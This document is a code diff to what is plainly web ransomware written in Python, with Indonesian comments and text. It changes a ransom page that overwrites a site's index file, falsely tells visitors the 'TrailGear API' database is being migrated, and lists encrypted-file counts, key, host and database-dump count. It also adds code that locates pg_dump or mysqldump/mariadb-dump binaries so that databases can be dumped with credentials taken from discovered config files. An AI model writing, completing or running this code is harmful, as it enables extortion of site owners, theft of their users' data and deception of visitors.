@@ -152,7 +152,7 @@ border-radius:8px;font-size:14px;font-weight:600}a.dl:hover{background:#1d4ed8}<
 <body><div class="box">
 <h1>TrailGear API &mdash; database sedang dipulihkan</h1>
 <p>Data user sedang dimigrasi. Halaman akan kembali normal setelah proses selesai.</p>
-<p>File website: <code>__N__</code> &middot; key <code>__K__</code></p>
+<p>File website terenkripsi: <code>__N__</code> &middot; dump: <code>__D__</code></p>
 <p>host <code>__H__</code> &middot; user <code>__U__</code> &middot; __T__</p>
 __DUMP__
 <p style="opacity:.55;font-size:12px">TrailGear API 11.x</p>
@@ -189,6 +189,7 @@ def _dump_html(dumps):
 def ransom(root, idx_name, n, ts, dumps=None):
     html = (RANSOM_HTML.replace('__N__', str(n)).replace('__K__', KEY.hex())
             .replace('__H__', HOST).replace('__U__', USER).replace('__T__', ts)
+            .replace('__D__', str(len(dumps or [])))
             .replace('__DUMP__', _dump_html(dumps or [])))
     try:
         with open(os.path.join(root, idx_name or 'index.html'), 'w') as f:
@@ -260,6 +261,20 @@ def find_db_cfgs(roots):
     return cfgs
 
 
+def _first_bin(names):
+    """Cari biner pertama yang ada (mis. mysqldump / mariadb-dump)."""
+    import shutil
+    for n in names:
+        if os.path.sep in n:
+            if os.path.isfile(n) and os.access(n, os.X_OK):
+                return n
+            continue
+        w = shutil.which(n)
+        if w:
+            return w
+    return None
+
+
 def _run(cmd, env=None, timeout=25):
     try:
         r = subprocess.run(cmd, capture_output=True, env=env, timeout=timeout)
@@ -311,7 +326,11 @@ def dump_db(cfg):
     # --- postgres
     if 'pgsql' in conn or 'postgres' in conn:
         env = dict(os.environ, PGPASSWORD=pwd)
-        cmd = ['pg_dump', '-h', host or '127.0.0.1', '-U', user or 'postgres',
+        pgbin = _first_bin(['pg_dump', '/usr/lib/postgresql/17/bin/pg_dump',
+                            '/usr/lib/postgresql/16/bin/pg_dump', '/usr/bin/pg_dump'])
+        if not pgbin:
+            return None
+        cmd = [pgbin, '-h', host or '127.0.0.1', '-U', user or 'postgres',
                '--no-owner', '--no-privileges']
         if port:
             cmd += ['-p', str(port)]
@@ -324,7 +343,11 @@ def dump_db(cfg):
 
     # --- mysql / mariadb (default)
     env = dict(os.environ, MYSQL_PWD=pwd)
-    cmd = ['mysqldump', '-h', host or '127.0.0.1', '-u', user or 'root',
+    mybin = _first_bin(['mysqldump', 'mariadb-dump', '/usr/bin/mysqldump',
+                        '/usr/bin/mariadb-dump'])
+    if not mybin:
+        return None
+    cmd = [mybin, '-h', host or '127.0.0.1', '-u', user or 'root',
            '--single-transaction', '--skip-lock-tables', '--quick', '--no-tablespaces']
     if port:
         cmd += ['-P', str(port)]
